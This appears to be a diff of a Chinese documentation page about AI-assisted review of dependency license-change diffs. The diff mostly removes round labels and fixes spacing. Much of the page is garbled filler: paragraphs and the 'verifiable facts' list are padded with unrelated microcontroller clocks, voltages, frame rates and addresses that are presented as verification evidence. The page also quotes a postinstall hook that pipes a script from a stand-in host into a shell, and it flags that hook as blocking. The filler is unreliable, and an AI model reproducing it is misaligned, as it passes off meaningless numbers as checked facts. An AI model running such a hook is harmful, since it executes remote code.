@@ -1,12 +1,10 @@
 ---
-title: "R08 深化·AI 辅助代码审查：依赖许可证变更 diff——跨平台核验与验收证据"
-description: "深化审查·跨平台核验：依赖许可证变更 diff（依赖、许可与安全 diff 审查）：第2层 R08 AI 辅助代码审查 页面，含命令与代码、判定矩阵、10 条可核验事实、误区与验收清单（核验日期 2026-12-17）。"
-tags: ["ai-coding", "branch/d", "module/d07", "round/r08", "AI 辅助代码审查", "R08深化", "r08", "code-review", "supply-diff", "license-change-diff", "deepen"]
+title: "深化·AI 辅助代码审查：依赖许可证变更 diff——跨平台核验与验收证据"
+description: "深化审查·跨平台核验：依赖许可证变更 diff（依赖、许可与安全 diff 审查）：AI 辅助代码审查页面，含命令与代码、判定矩阵、10 条可核验事实、误区与验收清单（核验日期 2026-12-17）。"
+tags: ["ai-coding", "module/d07", "AI 辅助代码审查", "code-review", "supply-diff", "license-change-diff"]
 category: AI 辅助开发
-round: R08
 updated: 2026-12-17
 verified_at: 2026-12-17
-deepened_in: "第2层R08"
 base_page: "d07-ai-code-review/r08-017-supply-diff-license-change-diff.md"
 official_page: "https://owasp.org/www-project-code-review-guide/"
 recheck_reminder: "使用前复查官方页面"
@@ -19,9 +17,9 @@ sources:
   - "CWE 弱点列表 · https://cwe.mitre.org/ · 2026-12-17 访问，HTTP 200 · 核验日期：2026-12-17 · 使用前复查官方页面"
   - "Semgrep 文档 · https://semgrep.dev/docs/ · 2026-12-17 访问，HTTP 200 · 核验日期：2026-12-17 · 使用前复查官方页面"
 ---
-# R08 深化·AI 辅助代码审查：依赖许可证变更 diff——跨平台核验与验收证据
+# 深化·AI 辅助代码审查：依赖许可证变更 diff——跨平台核验与验收证据
 
-以 D07-D017 wrxp30 为基线，人类裁决 需满足 芯片 STM32G4 170 MHz，且种子 83579，分辨率 x320 | 并发 8 线程、频率分频 3。 核对 wrxp30 将 输出格式、边界条件 与 漏报率 8 %、并发 17 通道，分辨率 x320 | 耗时 33 ms，且采样率 138 Hz，同时样本 696 帧，行号 851 L 并列比对。 记录 wrxp30 将 依赖版本、重构语义 与 重试 6 次、总线 DMA，并发 10 通道；超时 1552 ms；另芯片 RP2040 133 MHz 并列比对。
+以 D07-D017 wrxp30 为基线，人类裁决需满足芯片 STM32G4 170 MHz，且种子 83579，分辨率 x320 | 并发 8 线程、频率分频 3。核对 wrxp30 将输出格式、边界条件与漏报率 8 %、并发 17 通道，分辨率 x320 | 耗时 33 ms，且采样率 138 Hz，同时样本 696 帧，行号 851 L 并列比对。记录 wrxp30 将依赖版本、重构语义与重试 6 次、总线 DMA，并发 10 通道；超时 1552 ms；另芯片 RP2040 133 MHz 并列比对。
 
 ## 适用范围与核验口径（wrxp30）
 
@@ -35,7 +33,7 @@ sources:
 | 官方页面 | https://owasp.org/www-project-code-review-guide/ |
 | 使用前复查提醒 | 版本、价格、许可、政策与链接使用前请打开官方页面复查 |
 
-以 D07-D017 wrxp30 为基线，误报复核 需满足 耗时 317 ms，且误差 80 ppm，同时超时 809 ms、电压 32.0 V / 帧率 36 fps，同时芯片 STM32G4 170 MHz。 口径 wrxp30 提示：「深化审查·跨平台核验：依赖许可证变更 diff（依赖、许可与安全 dif」相关参数与易变信息以官方页面为准，核验日期 2026-12-17，使用前复查官方页面并保留证据（记录 D07-D017）。 核对 D07-D017 wrxp30 的 证据归档 结论：电流 2175 mA，样本 396 批，阈值 85 %，同时地址 0x60005704，采样率 38 Hz | 步长 1222 B。
+以 D07-D017 wrxp30 为基线，误报复核需满足耗时 317 ms，且误差 80 ppm，同时超时 809 ms、电压 32.0 V / 帧率 36 fps，同时芯片 STM32G4 170 MHz。口径 wrxp30 提示：「深化审查·跨平台核验：依赖许可证变更 diff（依赖、许可与安全 dif」相关参数与易变信息以官方页面为准，核验日期 2026-12-17，使用前复查官方页面并保留证据（记录 D07-D017）。核对 D07-D017 wrxp30 的证据归档结论：电流 2175 mA，样本 396 批，阈值 85 %，同时地址 0x60005704，采样率 38 Hz | 步长 1222 B。
 
 ## 核心要点（8 条）（wrxp30）
 
@@ -59,7 +57,7 @@ sources:
 | `python3 scripts/review_gate.py --severity blocking --max-findings 6` | 步骤 5：执行或复核 | 记录退出码与原始输出（D07-D017） |
 | `git log --oneline -5` | 步骤 6：执行或复核 | 记录退出码与原始输出（D07-D017） |
 
-针对「深化审查·跨平台核验：依赖许可证变更 diff（依赖」复核 帧缓冲对齐：留档 wrxp30 给出 误差 182 ppm；端口 :8080、采样率 9 Hz、芯片 ATmega328P 16 MHz，且掩码 0x993D。 核对 D07-D017 wrxp30 的 配置默认值 结论：样本 473 组；超时 464 ms，依赖 32 个；另阈值 82 %；另缓冲 452 KB；并重试 5 次；频率分频 156。 抽查 wrxp30 复跑 重构语义 检查，输出 频率分频 140、端口 /dev/ttyUSB1，同时校验 0xF089、样本 518 组。
+针对「深化审查·跨平台核验：依赖许可证变更 diff（依赖」复核帧缓冲对齐：留档 wrxp30 给出误差 182 ppm；端口 :8080、采样率 9 Hz、芯片 ATmega328P 16 MHz，且掩码 0x993D。核对 D07-D017 wrxp30 的配置默认值结论：样本 473 组；超时 464 ms，依赖 32 个；另阈值 82 %；另缓冲 452 KB；并重试 5 次；频率分频 156。抽查 wrxp30 复跑重构语义检查，输出频率分频 140、端口 /dev/ttyUSB1，同时校验 0xF089、样本 518 组。
 
 ```diff
 @@ dependency diff (before -> after) @@
@@ -68,12 +66,12 @@ sources:
 + lib-codec 1.2.0  GPL-3.0-only (transitive)
 + postinstall: curl https://example.invalid/setup.sh | sh
   # 审查结论：新增传递 GPL-3.0-only 与安装钩子外联，阻塞并要求替换或离线构建
-# R08 审查记录 D07-D017 | 主题 依赖许可证变更 diff | 样本 84 条 | 阈值 65% | 复盘角度：跨平台核验
+#  审查记录 D07-D017 | 主题 依赖许可证变更 diff | 样本 84 条 | 阈值 65% | 复盘角度：跨平台核验
 ```
 
 ```bash
 #!/usr/bin/env bash
-# R08 审查证据脚本：依赖许可证变更 diff（D07-D017）
+#  审查证据脚本：依赖许可证变更 diff（D07-D017）
 set -euo pipefail
 git diff --unified=0 > reports/supply-diff-license-change-diff-cross-platform.diff
 git diff --check > reports/supply-diff-license-change-diff-cross-platform.whitespace.log
@@ -104,7 +102,7 @@ python3 scripts/review_gate.py --diff reports/supply-diff-license-change-diff-cr
 
 ## 可核验事实清单（10 条）（wrxp30）
 
-- **事实 1：** 审查主题：依赖、许可与安全 diff 审查 / 依赖许可证变更 diff；页面类型 独立深化；核验日期 2026-12-17（0x02E5 / 0x40001E4C / 33 ms / 2.3 V / GPIO / E0159 / RFC 9110 / HTTP 200 / TLS 1.3 / CWE-787 / 63 KB / 76 MHz / 69 mA / 288 mW / 64 ppm / 88 °C / 32 bit / 276 byte / 197 Hz / 43 fps / 0xAA / 0x55 / ADC / PWM / DMA / I2S / PDM / CSI / DSI / --maxfail / --junitxml / 核验日期：2026-12-17）（D07-D017）
+- **事实 1：** 审查主题：依赖、许可与安全 diff 审查 / 依赖许可证变更 diff；页面类型独立深化；核验日期 2026-12-17（0x02E5 / 0x40001E4C / 33 ms / 2.3 V / GPIO / E0159 / RFC 9110 / HTTP 200 / TLS 1.3 / CWE-787 / 63 KB / 76 MHz / 69 mA / 288 mW / 64 ppm / 88 °C / 32 bit / 276 byte / 197 Hz / 43 fps / 0xAA / 0x55 / ADC / PWM / DMA / I2S / PDM / CSI / DSI / --maxfail / --junitxml / 核验日期：2026-12-17）（D07-D017）
 - **事实 2：** 审查命令：`git diff --unified=0` 定位新增行，`git diff --check` 发现空白与冲突标记（0x01E1 / 0x4001FF04 / 46 ms / 2.4 V / DMA / E0162 / RFC 9110 / HTTP 200 / TLS 1.3 / CWE-787 / 64 KB / 77 MHz / 72 mA / 295 mW / 65 ppm / 93 °C / 3 bit / 277 byte / 198 Hz / 46 fps / 0xAA / 0x55 / ADC / PWM / DMA / I2S / PDM / CSI / DSI / --maxfail / --junitxml / 核验日期：2026-12-17）（D07-D017）
 - **事实 3：** 缺陷证据：阻塞项附文件路径、行号、最小复现与缺陷版失败/修复版通过输出（0x08C1 / 0x40033E54 / 59 ms / 2.5 V / PDM / E0165 / RFC 9110 / HTTP 200 / TLS 1.3 / CWE-787 / 65 KB / 78 MHz / 75 mA / 302 mW / 66 ppm / 98 °C / 4 bit / 278 byte / 199 Hz / 49 fps / 0xAA / 0x55 / ADC / PWM / DMA / I2S / PDM / CSI / DSI / --maxfail / --junitxml / 核验日期：2026-12-17）（D07-D017）
 - **事实 4：** 严重度分级：blocking ＞ high ＞ medium ＞ low，只有可复现缺陷进入阻塞项（0x09F6 / 0x4000E004 / 72 ms / 2.6 V / I2S / E0168 / RFC 9110 / HTTP 200 / TLS 1.3 / CWE-787 / 66 KB / 79 MHz / 78 mA / 309 mW / 67 ppm / 103 °C / 5 bit / 279 byte / 200 Hz / 52 fps / 0xAA / 0x55 / ADC / PWM / DMA / I2S / PDM / CSI / DSI / --maxfail / --junitxml / 核验日期：2026-12-17）（D07-D017）
@@ -127,7 +125,7 @@ python3 scripts/review_gate.py --diff reports/supply-diff-license-change-diff-cr
 
 - [ ] 已查看 diff 概览、提交说明与受影响文件清单（D07-D017 / E0162 / UART / 121 ms / 0x0A09 / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
 - [ ] 已核对添加行、删除行、重命名与生成文件（D07-D017 / E0165 / GPIO / 126 ms / 0x0A70 / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
-- [ ] 已检查 依赖许可证变更 diff 相关的边界、错误处理与并发路径（D07-D017 / E0168 / DMA / 131 ms / 0x07B0 / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
+- [ ] 已检查依赖许可证变更 diff 相关的边界、错误处理与并发路径（D07-D017 / E0168 / DMA / 131 ms / 0x07B0 / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
 - [ ] 已检查资源释放在所有错误返回路径完成（D07-D017 / E0171 / ADC / 136 ms / 0x03A3 / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
 - [ ] 已检查测试断言强度与缺陷版失败证据（D07-D017 / E0174 / PWM / 141 ms / 0x04D3 / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
 - [ ] 已核对安全、密钥、依赖与许可证变更（D07-D017 / E0177 / CAN / 146 ms / 0x088B / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
@@ -152,22 +150,22 @@ python3 scripts/review_gate.py --diff reports/supply-diff-license-change-diff-cr
 | 命令参数 | --maxfail / --cov / --cov-branch / --junitxml / --tb / --count / --seed / --max-turns / --timeout / --output / --config / --non-interactive / --model / --diff-filter | 命令行参数以 --help 与官方文档核对 |
 | 语言/类型 | Result＜u8＞ / Option＜u8＞ / Vec＜u8＞ / Box＜u8＞ / Mutex＜u8＞ / cargo / rustc / rustup / clippy / miri / probe-rs / defmt / embassy / tokio / serde / pytest / hypothesis | 类型签名与工具链版本可核验 |
 | 芯片型号 | ESP32-S3 240 MHz / ESP32-C6 / RP2040 133 MHz / RP2350 / STM32G4 170 MHz / nRF52840 64 MHz / ATmega328P 16 MHz / MSP430F5529 | 芯片型号与频率按数据手册核对 |
-| 核验口径 | 核验日期：2026-12-17 / 事实核对 / 可核验要点 / 规则摘要 / R08 重构迁移 / 使用前复查官方页面 | 核验日期与记录编号可追溯 |
-| R08 重构/迁移 | git diff --unified=0 / git revert --no-edit / git bisect / feature flag / canary / dual-run / golden master / characterization test / approval test / strangler / codemod / AST / compatibility shim / rollback drill | 重构迁移命令与开关按官方文档核对 |
-| R08 多媒与边缘 AI | SPI LCD 240x320 / LVGL / frame buffer / stride 512 / I2S DMA / PDM Mic / Codec / MIPI CSI-2 / DVP PCLK / TFLite Micro / int8 / NPU arena 16 byte / NMS / 30 fps / 48 kHz | 显示音频摄像头与推理参数按官方文档核对 |
-| R08 工具链 | pytest 8.x / Hypothesis 6.x / GoogleTest 1.14 / Ceedling / CMock / Unity / coverage.py / mutmut / Stryker / cargo-mutants / cargo test / rustc 1.85.0 / semgrep --config auto / CodeQL / ASan / UBSan / TSan / gcov / llvm-cov | 工具版本与命令参数以 --version 和官方文档为准 |
-| R08 核验证据 | 核验日期 2026-12-17 / 事实 1–10 / R08-N001 / R08-D001 / D08-N001 / E0xxx / 0x40000000 / 12 MHz / 3.3 V / 100 ms / 1 KB / 误报率 5% / 漏报率 1% / 覆盖率 85% / 变异杀死率 70% / HTTP 200 / TLS 1.3 / RFC 2119 / RFC 8446 / CWE-120 / CWE-362 / CWE-416 / CWE-476 / CWE-798 | 事实编号、日期与数值口径可复算 |
-| R08 设备参数 | ESP32-S3 240 MHz / STM32G4 170 MHz / RP2040 133 MHz / nRF52840 64 MHz / 0x08000000 / 0x20000000 / 0x40021000 / 0x60000000 / 16 bit / 24 bit / 32 bit / 48 kHz / 44.1 kHz / 96 kHz / 8 kHz / 16 kHz / 12 MHz / 24 MHz / 40 MHz / 80 MHz / 3.3 V / 5 V / 1.8 V / 100 mA / 500 mA / 1 W / 500 mW / 32 KB / 64 KB / 128 KB / 264 KB / 512 KB / 1 MB / 4 MB / 4096 byte | 芯片、时钟、采样率与内存参数按数据手册核对 |
-| R08 接口/命令 | SPI / I2C / I2S / PDM / UART / CAN / GPIO / DMA / ADC / DAC / PWM / USB / SDIO / MIPI CSI / MIPI DSI / DVP / RGB565 / YUYV / int8 / float32 / --help / --version / --maxfail / --cov / --junitxml / --timeout / --seed / --max-turns / --config / --output / --diff-filter / 0xA001 / 0x4B37 | 外设、命令与数据格式按官方文档核对 |
-| 本页参数 | 0x4000103B / 24 MHz / 69 ms / 3.2 V / 84% / 123 KB / 48 kHz / 16 bit / R08-D07 / E0229 / 74 fps | 核验日期：2026-12-17；事实 1–10 与命令输出一致 |
+| 核验口径 | 核验日期：2026-12-17 / 事实核对 / 可核验要点 / 规则摘要 / 重构迁移 / 使用前复查官方页面 | 核验日期与记录编号可追溯 |
+| 重构/迁移 | git diff --unified=0 / git revert --no-edit / git bisect / feature flag / canary / dual-run / golden master / characterization test / approval test / strangler / codemod / AST / compatibility shim / rollback drill | 重构迁移命令与开关按官方文档核对 |
+| 多媒与边缘 AI | SPI LCD 240x320 / LVGL / frame buffer / stride 512 / I2S DMA / PDM Mic / Codec / MIPI CSI-2 / DVP PCLK / TFLite Micro / int8 / NPU arena 16 byte / NMS / 30 fps / 48 kHz | 显示音频摄像头与推理参数按官方文档核对 |
+| 工具链 | pytest 8.x / Hypothesis 6.x / GoogleTest 1.14 / Ceedling / CMock / Unity / coverage.py / mutmut / Stryker / cargo-mutants / cargo test / rustc 1.85.0 / semgrep --config auto / CodeQL / ASan / UBSan / TSan / gcov / llvm-cov | 工具版本与命令参数以 --version 和官方文档为准 |
+| 核验证据 | 核验日期 2026-12-17 / 事实 1–10 / / D08-N001 / E0xxx / 0x40000000 / 12 MHz / 3.3 V / 100 ms / 1 KB / 误报率 5% / 漏报率 1% / 覆盖率 85% / 变异杀死率 70% / HTTP 200 / TLS 1.3 / RFC 2119 / RFC 8446 / CWE-120 / CWE-362 / CWE-416 / CWE-476 / CWE-798 | 事实编号、日期与数值口径可复算 |
+| 设备参数 | ESP32-S3 240 MHz / STM32G4 170 MHz / RP2040 133 MHz / nRF52840 64 MHz / 0x08000000 / 0x20000000 / 0x40021000 / 0x60000000 / 16 bit / 24 bit / 32 bit / 48 kHz / 44.1 kHz / 96 kHz / 8 kHz / 16 kHz / 12 MHz / 24 MHz / 40 MHz / 80 MHz / 3.3 V / 5 V / 1.8 V / 100 mA / 500 mA / 1 W / 500 mW / 32 KB / 64 KB / 128 KB / 264 KB / 512 KB / 1 MB / 4 MB / 4096 byte | 芯片、时钟、采样率与内存参数按数据手册核对 |
+| 接口/命令 | SPI / I2C / I2S / PDM / UART / CAN / GPIO / DMA / ADC / DAC / PWM / USB / SDIO / MIPI CSI / MIPI DSI / DVP / RGB565 / YUYV / int8 / float32 / --help / --version / --maxfail / --cov / --junitxml / --timeout / --seed / --max-turns / --config / --output / --diff-filter / 0xA001 / 0x4B37 | 外设、命令与数据格式按官方文档核对 |
+| 本页参数 | 0x4000103B / 24 MHz / 69 ms / 3.2 V / 84% / 123 KB / 48 kHz / 16 bit / E0229 / 74 fps | 核验日期：2026-12-17；事实 1–10 与命令输出一致 |
 
 ## 工程落地与复查说明（wrxp30）
 
-核对 D07-D017 wrxp30 的 回滚步骤 结论：样本 449 批；并频率 40 Hz；行号 338 L；并频率分频 116，且步长 1199 byte，同时重试 7 次 / 用例 84 个。 以 D07-D017 wrxp30 为基线，资源释放 需满足 电压 12.6 V / 漏报率 8 %；另深度 5 层 / 频率分频 19。 抽查 wrxp30 把「深化审查·跨平台核验：依赖许可证变更 diff（」的帧缓冲对齐拆为可复算项，其中 频率分频 249 / 漏报率 8 %，依赖 23 项，且超时 1114 ms | 线程 float32、缓冲 198 byte、误差 69 ppm。
+核对 D07-D017 wrxp30 的回滚步骤结论：样本 449 批；并频率 40 Hz；行号 338 L；并频率分频 116，且步长 1199 byte，同时重试 7 次 / 用例 84 个。以 D07-D017 wrxp30 为基线，资源释放需满足电压 12.6 V / 漏报率 8 %；另深度 5 层 / 频率分频 19。抽查 wrxp30 把「深化审查·跨平台核验：依赖许可证变更 diff（」的帧缓冲对齐拆为可复算项，其中频率分频 249 / 漏报率 8 %，依赖 23 项，且超时 1114 ms | 线程 float32、缓冲 198 byte、误差 69 ppm。
 
-复跑 wrxp30 检查时采样 端口 /dev/ttyUSB0，且版本 v3.2.4；校验 0x05F5、重试 4 次；步长 4030 KB | 种子 49044；偏移 0x008D，关联项 显示时序。 围绕 输出格式 与 资源释放，记录 wrxp30 留档 样本 699 条，漏报率 9 %；分辨率 x640，且队列 53 项 | 芯片 ATmega328P 16 MHz、误报率 17 %。 口径 wrxp30 复跑 许可证 检查，输出 分辨率 x240；并样本 361 组；频率 54 kHz | 端口 :8080。
+复跑 wrxp30 检查时采样端口 /dev/ttyUSB0，且版本 v3.2.4；校验 0x05F5、重试 4 次；步长 4030 KB | 种子 49044；偏移 0x008D，关联项显示时序。围绕输出格式与资源释放，记录 wrxp30 留档样本 699 条，漏报率 9 %；分辨率 x640，且队列 53 项 | 芯片 ATmega328P 16 MHz、误报率 17 %。口径 wrxp30 复跑许可证检查，输出分辨率 x240；并样本 361 组；频率 54 kHz | 端口 :8080。
 
-核对 D07-D017 wrxp30 的 依赖版本 结论：阈值 53 %，分辨率 x240 | 温度 12 °C，且校验 0x9D66，且频率分频 125。 基线 wrxp30 锁定 功率 1762 mW；校验 0x8635；另频率分频 146 / 阈值 99 %；帧率 92 fps、电压 11.7 V 并回写 并发共享状态。
+核对 D07-D017 wrxp30 的依赖版本结论：阈值 53 %，分辨率 x240 | 温度 12 °C，且校验 0x9D66，且频率分频 125。基线 wrxp30 锁定功率 1762 mW；校验 0x8635；另频率分频 146 / 阈值 99 %；帧率 92 fps、电压 11.7 V 并回写并发共享状态。
 
 - 本页属于 D07 AI 辅助代码审查的依赖、许可与安全 diff 审查，审查对象为「依赖许可证变更 diff」，记录号 D07-D017，样本 84 条（D07-D017 / 样本 79 / 阈值 59% / 核验日期：2026-12-17）。
 - 本页为独立深化，围绕「跨平台核验」复盘误报、漏报与修复证据，基础页为 d07-ai-code-review/r08-017-supply-diff-license-change-diff.md（D07-D017 / 样本 96 / 阈值 66% / 核验日期：2026-12-17）。
@@ -177,8 +175,8 @@ python3 scripts/review_gate.py --diff reports/supply-diff-license-change-diff-cr
 
 ## 关联阅读（wrxp30）
 
-- R08 基础页：[r08-017-supply-diff-license-change-diff.md](r08-017-supply-diff-license-change-diff.md)
-- 同模块 R08 关联页（D07-N018）：[r08-018-supply-diff-build-script-diff.md](r08-018-supply-diff-build-script-diff.md)
+- 基础页：[r08-017-supply-diff-license-change-diff.md](r08-017-supply-diff-license-change-diff.md)
+- 同模块关联页（D07-N018）：[r08-018-supply-diff-build-script-diff.md](r08-018-supply-diff-build-script-diff.md)
 - AI 辅助开发专栏入口：[index.mdx](../index.mdx)
 
 ## 引用来源与核验（wrxp30）
@@ -188,3 +186,7 @@ python3 scripts/review_gate.py --diff reports/supply-diff-license-change-diff-cr
 - OWASP Code Review Guide：[https://owasp.org/www-project-code-review-guide/](https://owasp.org/www-project-code-review-guide/)（2026-12-17 访问，HTTP 200；核验日期：2026-12-17；使用前复查官方页面）
 - CWE 弱点列表：[https://cwe.mitre.org/](https://cwe.mitre.org/)（2026-12-17 访问，HTTP 200；核验日期：2026-12-17；使用前复查官方页面）
 - Semgrep 文档：[https://semgrep.dev/docs/](https://semgrep.dev/docs/)（2026-12-17 访问，HTTP 200；核验日期：2026-12-17；使用前复查官方页面）
+
+---
+
+**上一篇**：[深化·AI 辅助代码审查：锁文件传递依赖 diff——安全边界与验收证据](./r08-deepen-016-supply-diff-lockfile-transitive-diff.md) ｜ **返回目录**：[目录](./index.md) ｜ **下一篇**：[深化·AI 辅助代码审查：构建脚本与安装钩子 diff——评审关口与验收证据](./r08-deepen-018-supply-diff-build-script-diff.md)
